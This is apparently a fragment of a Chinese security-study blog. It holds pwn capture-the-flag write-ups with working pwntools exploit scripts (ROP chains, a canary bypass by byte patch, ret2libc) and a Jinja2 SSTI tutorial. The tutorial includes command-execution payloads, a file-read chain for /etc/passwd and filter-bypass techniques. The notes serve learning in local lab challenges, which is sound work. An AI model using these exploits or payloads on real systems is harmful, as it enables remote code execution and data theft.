+xiaowu@localhost:~/Downloads/pwn-tiny-elf$ pwn checksec tiny[*] &#x27;/home/xiaowu/Downloads/pwn-tiny-elf/tiny&#x27;    Arch:     amd64-64-little    RELRO:    No RELRO    Stack:    No canary found    NX:       NX unknown - GNU_STACK missing    PIE:      No PIE (0x400000)    Stack:    Executable    RWX:      Has RWX segments
+
+栈可执行且存在可读、可写、可执行的内存段
+拖进IDA
+sub_400030    LOADstart         LOADsub_40008F    LOADsub_40012D    LOADsub_400148    LOADsub_4001D2    LOAD
+
+public startstart proc nearinc      eaxstart endp
+
+可以知道没有什么信息
+在gdb中动态调试一下
+Program received signal SIGINT, Interrupt.0x00000000004001ad in ?? ()LEGEND: STACK | HEAP | CODE | DATA | RWX | RODATA─────[ REGISTERS ]───── RAX  0xfffffffffffffe00 RBX  0 RCX  0x4001ad  ← lea rsi, [rip - 0x9a] RDX  0x66 RDI  0 RSI  0x7fffffffdce8 ← 0 R8   0x400125  ← 0x68732f6e69622f /* &#x27;/bin/sh&#x27; */ R9   0 R10  0xa R11  0x206 R12  0 R13  0 R14  0 R15  0x7fffffffdce0 → 0x40019c ← xor rax, rax RBP  0 RSP  0x7fffffffdce8 ← 0 RIP  0x4001ad  ← lea rsi, [rip - 0x9a]────────────────────────   0x4001a6       mov    edx, cs   0x4001a8       imul   edx, edx, 2   0x4001ab       syscall ► 0x4001ad       lea    rsi, [rip - 0x9a]        RSI =&gt; 0x40011a ← outsd dx, dword ptr [rsi]   0x4001b4       mov    rax, 1   0x4001bb       mov    edx, 9   0x4001c0       mov    rdi, rax                  RDI =&gt; 1   0x4001c3       syscall &lt;SYS_write&gt;   0x4001c5       xor    edi, edi                  EDI =&gt; 0   0x4001c7       xor    rsi, rsi                  RSI =&gt; 0   0x4001ca       xor    rdx, rdx                  RDX =&gt; 0────────────────────────00:0000│ rsi rsp  0x7fffffffdce8 ← 0... ↓              5 skipped06:0030│          0x7fffffffdd18 → 0x400141 ← call 0x4001d207:0038│          0x7fffffffdd20 ← 1────────────────────────► 0 0x4001ad  1 0x0────────────────────────Program received signal SIGINTpwndbg&gt; 
+
+发现
+R8   0x400125  ← 0x68732f6e69622f /* &#x27;/bin/sh&#x27; */
+
+得到了&#x2F;bin&#x2F;sh的地址
+且前面调用了syscall，查看一下前面的汇编
+imul edx, edx, 0x2：把代码段寄存器 CS 的值放入 EDX，再乘以 2。
+CS 通常为 0x33，故一共读取102字节
+pwndbg&gt; x/12i 0x40019c   0x40019c:    xor    rax,rax   0x40019f:    xor    rdi,rdi   0x4001a2:    lea    rsi,[r15+0x8]   0x4001a6:    mov    edx,cs   0x4001a8:    imul   edx,edx,0x2   0x4001ab:    syscall
+
+总结：这段代码是在调用 read(0, R15+8, 102)
+所以我们要找R15的真实值，以及这个缓冲区与返回地址之间的距离
+r15     0x7fffffffdce0     0x7fffffffdce0
+
+00:0000│ rsi rsp  0x7fffffffdce8 ← 0... ↓              5 skipped06:0030│          0x7fffffffdd18 → 0x400141 ← call 0x4001d2
+
+由图可以得到偏移量为0x30，即48、
+0x400030:    syscall
+
+又发现又syscall，故可以通过调用syscall来得到shell
+0x00000000004000a1 : pop rdi ; ret
+
+0x400123:    pop    rax0x400124:    ret
+
+找到设置rdi和rax的地址，构造一个syscall的rop链
+攻击脚本
+from pwn import *context.arch = &#x27;amd64&#x27;context.log_level = &#x27;debug&#x27;p = remote(&#x27;127.0.0.1&#x27;,35627)p.recvuntil(b&#x27;Do you want to say something to me?&#x27;)payload = b&#x27;A&#x27; * 48payload += p64(0x40000a)payload += p64(0x400125)payload += p64(0x400123)payload += p64(59)payload += p64(0x400030)print(&quot;payload length:&quot;, len(payload))p.send(payload)p.interactive()
+
+本题核心：xor解码
+用starti开始，再查看10条rip
+inc：+1
+jne：Jump if Not Equal，条件不相等时跳转。
+
+它检查零标志 ZF。
+如果 ZF&#x3D;0，就跳到 0x400134。
+如果 ZF&#x3D;1，就继续执行后面的指令。
+
+pwndbg&gt; x/10i $rip=&gt; 0x40008d:    inc    eax   0x40008f:    mov    r10d,0xa   0x400095:    cs jne 0x400134   0x40009c:    call   0x40008f   0x4000a1:    pop    rdi   0x4000a2:    ret   0x4000a3:    or     ah,BYTE PTR [rdi]   0x4000a5:    cs cs sub eax,0x2d302462   0x4000ac:    (bad)   0x4000ad:    (bad)
+
+跳转后查看指令
+pwndbg&gt; x/20i $rip=&gt; 0x400134:    mov    rax,QWORD PTR [rsp]   0x400138:    and    rsp,0xfffffffffffffff0   0x40013c:    call   0x400148   0x400141:    call   0x4001d2   0x400146:    ud2   0x400148:    sub    rsp,0x30   0x40014c:    mov    rdi,rax   0x40014f:    lea    r8,[rip+0xffffffffffffff4b]    # 0x4000a1   0x400156:    mov    r9d,0x84   0x40015c:    mov    cl,0x42   0x40015e:    xor    BYTE PTR [r8],cl   0x400161:    inc    r8   0x400164:    dec    r9d   0x400167:    jne    0x40015e   0x400169:    lea    rsi,[rip+0xffffffffffffff33]    # 0x4000a3   0x400170:    mov    edx,0x77   0x400175:    call   0x400030   0x40017a:    lea    rdi,[rip+0x0]    # 0x400181   0x400181:    and    rdi,0xfffffffffffff000   0x400188:    mov    esi,0x1000
+
+mov r9d,0x84：把0x84放入R9D，即处理132字节（这里的R9D是计数器，记录还剩多少字节需要处理）
+mov cl,0x42：把0x42放入CL，作为XOR密钥，每个字节都会与0x42做异或运算
+xor BYTE PTR [r8],cl：修改内存的指令
+dec：-1（计数器减到零时，ZF 就会被设置为 1）
+xor解码的范围：起始地址：0x4000a1结束地址：0x400124
+查看结束前的汇编指令
+0x400123:    pop    rax0x400124:    ret
+
+可用来构造rop链
+接着往下分析
+pwndbg&gt; x/8i $rip=&gt; 0x400170:    mov    edx,0x77   0x400175:    call   0x400030   0x40017a:    lea    rdi,[rip+0x0]    # 0x400181   0x400181:    and    rdi,0xfffffffffffff000   0x400188:    mov    esi,0x1000   0x40018d:    mov    edx,0x5   0x400192:    mov    eax,r10d   0x400195:    syscallpwndbg&gt; ni
+
+调用mprotect
+
+
+
+寄存器
+值
+含义
+
+
+
+RAX
+10
+mprotect 的系统调用编号
+
+
+RDI
+0x400000
+要修改权限的内存页起始地址
+
+
+RSI
+0x1000
+修改范围为 4096 字节
+
+
+RDX
+5
+设置为可读、可执行
+
+
+把 0x400000 开始的 4096 字节内存区域设置为可读、可执行，但不可写。
+pwn–ret2libc–canary绕过阅读题目信息
+cosmic-ray-1
+./pwn本身无法直接完成利用
+服务器会复制 ./pwn，按你的“宇宙射线”改变一个字节，运行补丁后的程序，把该进程的 /proc/&lt;pid&gt;/maps 发给你，最后把你发送的 exp（十六进制字节串）作为输入喂给它。
+要求：
+
+给出一个文件偏移（十六进制）和一个单字节机器码（十六进制）；
+再给出一段 exp（十六进制）；
+让打了该补丁后的程序输出 flag。
+
+（AwdPwnPatcher真的很好用，推荐学习）
+交互模式
+[1/1] Enter patch location (hex file offset): &lt;hex&gt;[1/1] Enter patch machine code (hex byte): &lt;hex byte&gt;&lt;... 子进程 maps ...&gt;[1/1] Enter exp (hex): &lt;hex payload&gt;
+
+通过后会收到 Well Done.和flag。
+附件
+
+pwn：目标程序，IBT&#x2F;SHSTK未实际启用
+libc.so.6、ld-linux-x86-64.so.2：与线上一致
+solve.py：解题模板，补全 ROUNDS 和 build_payload 即可
+
+运行
+python3 solve.pypython3 solve.py remote &lt;host&gt; &lt;port&gt;
+检查保护机制xiaowu@localhost:~/Downloads/pwn-cosmic-ray-1$ pwn checksec pwn[*] &#x27;/home/xiaowu/Downloads/pwn-cosmic-ray-1/pwn&#x27;    Arch:     amd64-64-little    RELRO:    Full RELRO    Stack:    Canary found    NX:       NX enabled    PIE:      PIE enabled
+
+拖进IDA
+int __fastcall main(int argc, const char **argv, const char **envp)&#123;  _BYTE buf[88]; // [rsp+0h] [rbp-60h] BYREF  unsigned __int64 v5; // [rsp+58h] [rbp-8h]  v5 = __readfsqword(0x28u);  puts(s: &quot;Haha, you can never bypass canary!&quot;);  read(fd: 0, buf, nbytes: 0xF0u);  return 0;&#125;
+
+读取240个字节，存在溢出，且从题目的话来看要绕过canary
+再看一下汇编指令
+buf= byte ptr -60hvar_8= qword ptr -8; __unwind &#123;endbr64push    rbpmov     rbp, rspsub     rsp, 60hmov     rax, fs:28hmov     [rbp+var_8], raxxor     eax, eaxlea     rax, msg_0        ; &quot;Haha, you can never bypass canary!&quot;mov     rdi, rax          ; scall    _putslea     rax, [rbp+buf]mov     edx, 0F0h         ; nbytesmov     rsi, rax          ; bufmov     edi, 0            ; fdcall    _readmov     eax, 0mov     rdx, [rbp+var_8]sub     rdx, fs:28hjz      short locret_1216
+
+call    __stack_chk_fail
+
+locret_1216:leaveretn; &#125; // starts at 11BDmain endp_text ends
+
+mov rax, fs:28h：读取 Canary
+mov [rbp+var_8], rax：将canary保存到 var_8
+栈空间的排列
+高地址 ↑
+
+返回地址：8 字节 [rbp+8]
+保存的 RBP：8 字节 [rbp]
+Canary：8 字节 [rbp-8] 到 [rbp-1]
+缓冲区 buf：88 字节 [rbp-0x60] 到 [rbp-0x9]
+
+低地址 ↓
+故从 buf 起始位置到返回地址的偏移是 0x68，即 104 字节。
+jz 是 Jump if Zero，即“结果为零就跳转”。
+而我们要做的就是将jz改为jmp（无条件跳转）
+在IDA中看到jz那行命令的地址是0x120f
+又jmp的机器码是eb，故改完后是
+ROUNDS = [    (0x120f, 0xeb, &#x27;k1&#x27;)]
+
+由于题目已经帮我们找好了libc基址，故只需要找偏移就行
+system offset: 0x58750/bin/sh offset: 0x1cc42fret offset: 0x28a92pop rdi; ret offset: 0x10c08d
+
+再编写payload
+错误示例
+def build_payload(kind, libc_base):    system = libc_base + 0x58750    binsh  = libc_base + 0x1cc42f    ret    = libc_base + 0x28a92    pop_rdi = libc_base + 0x10c08d    payload = (    b&#x27;A&#x27; * 0x68    + p64(ret)    + p64(pop_rdi)    + p64(binsh)    + p64(system)    )    return payload
+
+由于本题与之前的不同，经锤子后得知需要让程序输出flag内容，不只是拿到&#x2F;bin&#x2F;sh
+最终payload
+def build_payload(kind, libc_base):    system = libc_base + 0x58750    binsh  = libc_base + 0x1cc42f    ret    = libc_base + 0x28a92    pop_rdi = libc_base + 0x10c08d    payload = (    b&#x27;A&#x27; * 0x68    + p64(ret)    + p64(pop_rdi)    + p64(binsh)    + p64(system)    )    payload = payload.ljust(0xf0, b&#x27;A&#x27;)    payload += b&#x27;cat flag\n&#x27;    return payload
+
+pwn–rop+ret2text依旧是上次卡了8h的题
+续接上次思路，上次将二段读理解成重新返回take_massage的地址，使其再次触发只能读取24字节的read
+经过CSDN和gpt的帮助，也是成功了解到是重新构造一个read，修改他的rdx，从而修改其读的字节数然后再构造rop链
+由于rsi一开始没变，还是rbp-0x58，故要覆盖前面所写的112个字节，，然后再写入我们构造的rop链
+填入我们之前已经找好的地址（ROPgadget --binary ./pwn --only &quot;pop|ret&quot;　　objdump -d ./pwn |grep &#39;system@plt&#39;）
+攻击脚本
+from pwn import *io=remote(&#x27;127.0.0.1&#x27;,35189)context.arch = &#x27;amd64&#x27;pop_rdi = 0x401250pop_rsi = 0x401252pop_rdx = 0x401254ret     = 0x40101aread    = 0x401090system  = 0x401080bss     = 0x4040A1rop = (    p64(pop_rdi) + p64(0) +    p64(pop_rsi) + p64(bss) +    p64(pop_rdx) + p64(0x8) +    p64(read) +    p64(pop_rdi) + p64(bss) +    p64(ret) +    p64(system))payload2 = b&#x27;A&#x27; * 0x70 + roppayload1 = b&#x27;A&#x27; * 0x58 + p64(pop_rdx) + p64(len(payload2)) + p64(read)io.send(payload1)io.send(payload2)io.send(b&#x27;/bin/sh\x00&#x27;)io.interactive()
+
+
+]]></content>
+      <categories>
+        <category>漏洞笔记</category>
+      </categories>
+      <tags>
+        <tag>Pwn</tag>
+        <tag>pwntools</tag>
+        <tag>shellcode</tag>
+        <tag>XOR</tag>
+        <tag>ret2libc</tag>
+        <tag>canary</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>SSTI 注入（Python 的 Jinja2 类）</title>
+    <url>/2026/12/19/ssti-jinja2/</url>
+    <content><![CDATA[这周主要学习了 SSTI 漏洞与 JS 的基础语法，这篇周报主要讲一下我对 SSTI 模板注入的学习。
+1. SSTI 注入介绍SSTI 就是服务器端模板注入（Server-Side Template Injection）。
+当前使用的一些框架，比如 Python 的 Flask、PHP 的 TP、Java 的 Spring 等，一般都采用成熟的 MVC 模式：用户的输入先进入 Controller 控制器，然后根据请求类型和请求的指令发送给对应的 Model 业务模型进行业务逻辑判断、数据库存取，最后把结果返回给 View 视图层，经过模板渲染展示给用户。
+漏洞成因就是服务端接收了用户的恶意输入以后，未经任何处理就将其作为 Web 应用模板内容的一部分，模板引擎在进行目标编译渲染的过程中，执行了用户插入的可以破坏模板的语句，因而可能导致了敏感信息泄露、代码执行、GetShell 等问题。其影响范围主要取决于模板引擎的复杂性。
+凡是使用模板的地方都可能会出现 SSTI 的问题，SSTI 不属于任何一种语言。沙盒绕过也不是 —— 沙盒绕过只是由于模板引擎发现了很大的安全漏洞，然后模板引擎设计出来的一种防护机制，不允许使用没有定义或者声明的模块，这适用于所有的模板引擎。
+2. SSTI 常用模板（Python 类）1. SSTI 注入模板判断古人云：对症下药。
+要利用 SSTI 漏洞，第一步是知道是哪种模板。
+
+这张图还是很好用的，我们就可以知道题目用的是哪种模板。今天我们主要了解 Python 的 Jinja2 类。
+2. 常利用的模板1. 利用 Jinja2 内置模板全局函数如：
+&#123;&#123;lipsum.__globals__[&#x27;os&#x27;].popen(&#x27;type flag.txt&#x27;).read()&#125;&#125;# or&#123;&#123;lipsum.__globals__[&#x27;os&#x27;].popen(&#x27;cat /flag&#x27;).read()&#125;&#125;
+
+这其中的 lipsum 就是 Jinja2 的内置函数。具体关系如下：
+lipsum（Jinja2 内置模板全局函数）  └─ __globals__      → jinja2 所在模块的全局命名空间（dict）       └─ [&#x27;os&#x27;]      → os 模块（jinja2.utils 里 import os）            └─ popen(&#x27;type flag.txt&#x27;).read()
+
+实际上在模板引擎内部执行的是：
+import jinja2.utils as uprint(u.__globals__[&#x27;os&#x27;].popen(&#x27;type flag.txt&#x27;).read())
+
+特点：短、稳、不依赖下标，但依赖默认全局和较宽松的过滤。
+2. 全局类如：
+&#123;&#123;&#x27;&#x27;.__class__.__base__.__subclasses__()[n].__init__.__globals__[&#x27;os&#x27;].popen(&#x27;id&#x27;).read()&#125;&#125;
+
+拆开看：
+
+&#39;&#39;：空字符，作为一个利用的起点；
+.__class__：取对象的类；
+.__base__：取该类的父类；
+.__subclasses__()：列出该类的全部子类；
+.__subclasses__()[n]：取出特定子类；
+.__init__：这个类的初始化方法；
+.__globals__：这个方法定义所在的模块的全局字典。
+
+然后就调用 os 的 popen 方法，来实现自己的目标。
+其中下标 n 的寻找有多种方法，可用 Python 或直接找。
+一些常用的子类。
+SSTI 里常被利用的子类（Jinja2 &#x2F; Python ≥ 3.8）大致分成几类：导入模块、执行命令、读取文件。核心都是先拿到 object.__subclasses__() 列表，再找到「其 __init__.__globals__ 里有 os、sys、__builtins__」的类。
+
+
+
+类名
+用途
+常见链
+
+
+
+subprocess.Popen
+直接命令执行（RCE）
+&#39;&#39;.__class__.__base__.__subclasses__()[i].__init__.__globals__[&#39;os&#39;].popen(&#39;id&#39;).read()
+
+
+os._wrap_close
+从 os 模块命名空间拿 sys &#x2F; __builtins__，再取 os 执行命令
+&#39;&#39;.__class__.__base__.__subclasses__()[i].__init__.__globals__[&#39;sys&#39;].modules[&#39;os&#39;].popen(&#39;id&#39;).read()
+
+
+warnings.catch_warnings
+拿 __builtins__，用 __import__(&#39;os&#39;) 执行命令
+&#39;&#39;.__class__.__base__.__subclasses__()[i].__init__.__globals__[&#39;__builtins__&#39;][&#39;__import__&#39;](&#39;os&#39;).popen(&#39;id&#39;).read()
+
+
+_frozen_importlib.BuiltinImporter
+导入 &#x2F; 获取指定模块（如 os）
+&#39;&#39;.__class__.__base__.__subclasses__()[i].load_module(&#39;os&#39;)
+
+
+_frozen_importlib_external.FileLoader
+任意文件读取
+&#39;&#39;.__class__.__base__.__subclasses__()[i].get_data(0, &#39;/etc/passwd&#39;).decode()
+
+
+_sitebuiltins._Printer &#x2F; site.Quitter
+老版本常用入口，拿 sys &#x2F; __builtins__ 再 import os
+&#39;&#39;.__class__.__base__.__subclasses__()[i].__init__.__globals__[&#39;__builtins__&#39;][&#39;__import__&#39;](&#39;os&#39;).popen(&#39;id&#39;).read()
+
+
+socketserver.BaseServer &#x2F; BaseRequestHandler
+__init__.__globals__ 直接含 os，可命令执行
+&#39;&#39;.__class__.__base__.__subclasses__()[i].__init__.__globals__[&#39;os&#39;].popen(&#39;id&#39;).read()
+
+
+flask.config.Config
+Flask 题通过 config 对象拿 os &#x2F; 配置
+&#123;&#123;config.__class__.__init__.__globals__[&#39;os&#39;].popen(&#39;id&#39;).read()&#125;&#125;
+
+
+任意带模块 globals 的类
+通用逃逸：进入该类所在模块的全局字典
+&#39;&#39;.__class__.__base__.__subclasses__()[i].__init__.__globals__[&#39;模块名&#39;]
+
+
+3. SSTI 过滤这些天我做了一些简单的 SSTI 注入题，过滤是一个最大的难点。
+常见过滤有关键字、字符、环境、结构。
+目前我就会几种过滤。
+1. 关键字过滤如过滤 __class__、lipsum、__base__、__globals__ 等。
+题目有多种过滤方法，但办法总比困难多。
+1）拼接法
+&#123;&#123; lipsum.__globals__[&#x27;o&#x27;+&#x27;s&#x27;] &#125;&#125;                 &#123;# + 拼接 #&#125;&#123;&#123; lipsum.__globals__[&#x27;o&#x27;~&#x27;s&#x27;] &#125;&#125;                 &#123;# ~ 拼接 #&#125;&#123;&#123; lipsum.__globals__[&#x27;o&#x27;&#x27;s&#x27;] &#125;&#125;                  &#123;# 相邻字面量，编译期自动拼接 #&#125;&#123;&#123; lipsum.__globals__[[&#x27;o&#x27;,&#x27;s&#x27;]|join] &#125;&#125;          &#123;# join 过滤器 #&#125;&#123;&#123; lipsum.__globals__[&#x27;%s%s&#x27;|format(&#x27;o&#x27;,&#x27;s&#x27;)] &#125;&#125;  &#123;# format #&#125;&#123;&#123; lipsum.__globals__[&#x27;sso&#x27;|reverse] &#125;&#125;           &#123;# reverse 生成 #&#125;&#123;&#123; lipsum|attr(&#x27;__glo&#x27;+&#x27;bals__&#x27;)|attr(&#x27;get&#x27;)(&#x27;o&#x27;+&#x27;s&#x27;)|attr(&#x27;po&#x27;+&#x27;pen&#x27;)(&#x27;id&#x27;)|attr(&#x27;re&#x27;+&#x27;ad&#x27;)() &#125;&#125;  &#123;# attr() 拼接 #&#125;
+
+2）双写自嵌套
+如果过滤器对每个关键词只删除第一次出现，可以把关键词嵌在它自己中间：
+w = p + q写 p + w + q  →  过滤删掉中间的 w  →  剩 p + q = w
+
+其它方法我还在学习。
+2. 字符过滤
+
+
+被拦字符
+生成 &#x2F; 绕过方法
+
+
+
+_
+&#39;\x5f&#39;；&#39;&#123;0:c&#125;&#39; | format(95)；&#39;%c&#39; | format(95)
+
+
+\
+改用 format &#x2F; join &#x2F; + &#x2F; ~ 拼接生成字符串，不再用十六进制转义
+
+
+&#39; &quot;
+值从 request.args、request.form、request.cookies 取；dict(...)；string 过滤器
+
+
++
+相邻字面量 &#39;a&#39;&#39;b&#39;、~、join 过滤器
+
+
+.
+[&#39;...&#39;] 下标、attr(&#39;...&#39;) 过滤器
+
+
+( )
+基本无法调用函数，考虑换入口 &#x2F; 换引擎 &#x2F; 利用过滤器隐式调用
+
+
+双大括号 &#123;&#123; ... &#125;&#125;
+改用 &#123;% print(...) %&#125;、&#123;% set %&#125;
+
+
+&#123;% %&#125;
+只用 &#123;&#123; ... &#125;&#125; 表达式；枚举子类改用 map(attribute=&#39;__name__&#39;)、list、first 等过滤器
+
+
+空格
+表达式里可省空格：&#123;%print(7*7)%&#125;；命令里用 $&#123;IFS&#125;、$@、%09
+
+
+/
+$&#123;PATH:0:1&#125;、$(printf &#39;\57&#39;)、通配符 cat /f*
+
+
+%
+改用 &#123;&#123; ... &#125;&#125;；URL 里用 %25 编码
+
+
+4. SSTI 注入题目1. 无过滤
+可知为 Python 的 Jinja2 类，直接利用模板：
+&#123;&#123;lipsum.__globals__[&#x27;os&#x27;].popen(&#x27;cat /flag&#x27;).read()&#125;&#125;
+
+得到 flag：
+flag&#123;n0_f1lt3r_just_say_h1&#125;
+
+2. 关键字过滤
+发现关键字被过滤了，我们可以尝试拼接法：
+&#123;&#123;&#x27;&#x27;[&#x27;__cla&#x27;+&#x27;ss__&#x27;]&#125;&#125;
+
+发现成功了：
+
+接着试：
+&#123;&#123;[&#x27;lip&#x27;+&#x27;sum&#x27;][&#x27;__glo&#x27;+&#x27;bals__&#x27;][&#x27;o&#x27;+&#x27;s&#x27;][&#x27;po&#x27;+&#x27;pen&#x27;](&#x27;type fl&#x27;+&#x27;ag2.txt&#x27;)[&#x27;re&#x27;+&#x27;ad&#x27;]()&#125;&#125;
+
+提交后我们发现返回 500。可以尝试一下全局法：
+&#123;&#123;&#x27;&#x27;[&#x27;__cla&#x27;+&#x27;ss__&#x27;][&#x27;__ba&#x27;+&#x27;se__&#x27;][&#x27;__subcl&#x27;+&#x27;asses__&#x27;]()&#125;&#125;
+
+得到：
+
+然后挑选可以利用的子类，我是用 Notepad++ 来找的：
+
+找到 subprocess.Popen，构建：
+&#123;&#123;&#x27;&#x27;[&#x27;__cla&#x27;+&#x27;ss__&#x27;][&#x27;__ba&#x27;+&#x27;se__&#x27;][&#x27;__subcl&#x27;+&#x27;asses__&#x27;]()[542].__dict__[&#x27;__in&#x27;+&#x27;it__&#x27;][&#x27;__glo&#x27;+&#x27;bals__&#x27;][&#x27;o&#x27;+&#x27;s&#x27;][&#x27;po&#x27;+&#x27;pen&#x27;](&#x27;type fl&#x27;+&#x27;ag2.txt&#x27;)[&#x27;re&#x27;+&#x27;ad&#x27;]()&#125;&#125;
+
+得到：
+flag&#123;kw_byp4ss_w1th_c0ncat&#125;
+
+3. 双大括号被过滤用 &#123;%print(...)%&#125; 类代替 &#123;&#123; ... &#125;&#125;：
+&#123;%print(lipsum.__globals__[&#x27;os&#x27;].popen(&#x27;type flag3.txt&#x27;).read())%&#125;
+
+得到：
+flag&#123;curly_braces_are_not_the_only_way&#125;
+
+5. 小结本篇文章主要讲了 SSTI 最入门、最基础的内容。SSTI 漏洞是一个很重要也很常见的漏洞，如果有任何错误的地方，希望大佬们能指出来，非常感谢~
+]]></content>
+      <categories>
+        <category>漏洞笔记</category>
+      </categories>
+      <tags>
+        <tag>周报</tag>
+        <tag>Web</tag>
+        <tag>SSTI</tag>
+        <tag>Jinja2</tag>
+        <tag>模板注入</tag>
+        <tag>Python</tag>
+      </tags>
+  </entry>
+</search>
